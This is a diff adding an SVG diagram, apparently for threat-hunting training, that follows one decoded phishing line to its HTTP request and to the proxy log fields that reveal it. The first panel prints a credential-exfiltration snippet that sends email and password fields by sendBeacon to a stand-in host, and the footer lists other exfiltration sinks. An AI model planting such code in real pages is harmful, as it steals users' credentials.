@@ -1,0 +1,73 @@
+<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 940 470" role="img" aria-label="From one decoded line of code to the HTTP request it produces and to the proxy log record in which that request is found, with matching fields linked">
+  <title>From decoded code to the wire to the proxy log</title>
+  <defs>
+    <style>
+      .bg    { fill: #0b0f1e; }
+      .card  { fill: #0d1528; stroke: #263a5e; stroke-width: 1; }
+      .ui    { font-family: ui-sans-serif, system-ui, -apple-system, Segoe UI, sans-serif; }
+      .mono  { font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace; font-size: 11px; }
+      .head  { fill: #cbd5e1; font-size: 12px; font-weight: 700; letter-spacing: .12em; }
+      .col   { fill: #94a3b8; font-size: 10px; font-weight: 700; letter-spacing: .08em; }
+      .code  { fill: #e2e8f0; }
+      .m     { fill: #fbbf24; }
+      .h     { fill: #7dd3fc; }
+      .t     { fill: #c4b5fd; }
+      .b     { fill: #6ee7b7; }
+      .val   { fill: #cbd5e1; font-size: 11.5px; }
+      .arrow { stroke: #64748b; stroke-width: 1.4; fill: none; }
+      .tip   { fill: #64748b; }
+    </style>
+  </defs>
+  <rect class="bg" width="940" height="470"/>
+  <text class="ui head" x="24" y="30">ONE LINE OF CODE, ONE REQUEST, ONE LOG RECORD</text>
+
+  <rect class="card" x="24" y="50" width="276" height="300" rx="6"/>
+  <text class="ui col" x="40" y="74">1 · THE DECODED CODE</text>
+  <text class="mono code" x="40" y="104">var d = "e=" +</text>
+  <text class="mono code" x="40" y="120">  encodeURIComponent(email) +</text>
+  <text class="mono code" x="40" y="136">  "&amp;p=" +</text>
+  <text class="mono code" x="40" y="152">  encodeURIComponent(pw);</text>
+  <text class="mono m" x="40" y="180">navigator.sendBeacon(</text>
+  <text class="mono h" x="40" y="196">  "https://formrelay.example</text>
+  <text class="mono h" x="40" y="212">   /k/next.php",</text>
+  <text class="mono b" x="40" y="228">  d);</text>
+  <text class="ui val" x="40" y="264">Sink: sendBeacon with a string.</text>
+  <text class="ui val" x="40" y="282">Source: two form fields.</text>
+  <text class="ui val" x="40" y="300">Body format: URL-encoded pairs,</text>
+  <text class="ui val" x="40" y="318">parameter names e and p.</text>
+
+  <rect class="card" x="332" y="50" width="276" height="300" rx="6"/>
+  <text class="ui col" x="348" y="74">2 · ON THE WIRE</text>
+  <text class="mono m" x="348" y="104">POST</text><text class="mono h" x="384" y="104">/k/next.php</text><text class="mono code" x="470" y="104"> HTTP/1.1</text>
+  <text class="mono code" x="348" y="122">Host: </text><text class="mono h" x="390" y="122">formrelay.example</text>
+  <text class="mono code" x="348" y="140">Content-Type: </text><text class="mono t" x="446" y="140">text/plain;</text>
+  <text class="mono t" x="348" y="156">  charset=UTF-8</text>
+  <text class="mono code" x="348" y="174">Content-Length: 43</text>
+  <text class="mono code" x="348" y="192">Sec-Fetch-Mode: no-cors</text>
+  <text class="mono code" x="348" y="210">(no Referer from a file:// page)</text>
+  <text class="mono b" x="348" y="238">e=j.ortiz%40tidewater.example</text>
+  <text class="mono b" x="348" y="254">&amp;p=Summer*2026</text>
+  <text class="ui val" x="348" y="300">sendBeacon always POSTs; a string</text>
+  <text class="ui val" x="348" y="318">body goes as text/plain.</text>
+
+  <rect class="card" x="640" y="50" width="276" height="300" rx="6"/>
+  <text class="ui col" x="656" y="74">3 · IN THE PROXY LOG</text>
+  <text class="ui col" x="656" y="104">METHOD</text><text class="mono m" x="770" y="104">POST</text>
+  <text class="ui col" x="656" y="128">HOST</text><text class="mono h" x="770" y="128">formrelay.example</text>
+  <text class="ui col" x="656" y="152">PATH</text><text class="mono h" x="770" y="152">/k/next.php</text>
+  <text class="ui col" x="656" y="176">CONTENT TYPE</text><text class="mono t" x="770" y="176">text/plain</text>
+  <text class="ui col" x="656" y="200">REFERER</text><text class="mono code" x="770" y="200">-</text>
+  <text class="ui col" x="656" y="224">BYTES OUT</text><text class="mono code" x="770" y="224">small</text>
+  <text class="ui col" x="656" y="248">BODY</text><text class="mono b" x="770" y="248">only with</text>
+  <text class="mono b" x="770" y="264">TLS inspection</text>
+  <text class="ui val" x="656" y="300">Hunt terms that outlive the domain:</text>
+  <text class="ui val" x="656" y="318">the path, POST, no Referer.</text>
+
+  <path class="arrow" d="M300 196 L332 196"/><path class="tip" d="M332 196 l-7 -4 v8 z"/>
+  <path class="arrow" d="M608 196 L640 196"/><path class="tip" d="M640 196 l-7 -4 v8 z"/>
+
+  <rect class="card" x="24" y="370" width="892" height="76" rx="6"/>
+  <text class="ui col" x="40" y="394">OTHER SINKS, OTHER SHAPES</text>
+  <text class="ui val" x="40" y="416">new Image().src = url + "?d=" + data: a GET, data in the query string.   fetch(..., {mode:"no-cors"}): only text/plain, form-urlencoded or multipart.</text>
+  <text class="ui val" x="40" y="434">WSH MSXML2.XMLHTTP: request comes from wscript.exe with a WinINet user agent, not from a browser.</text>
+</svg>
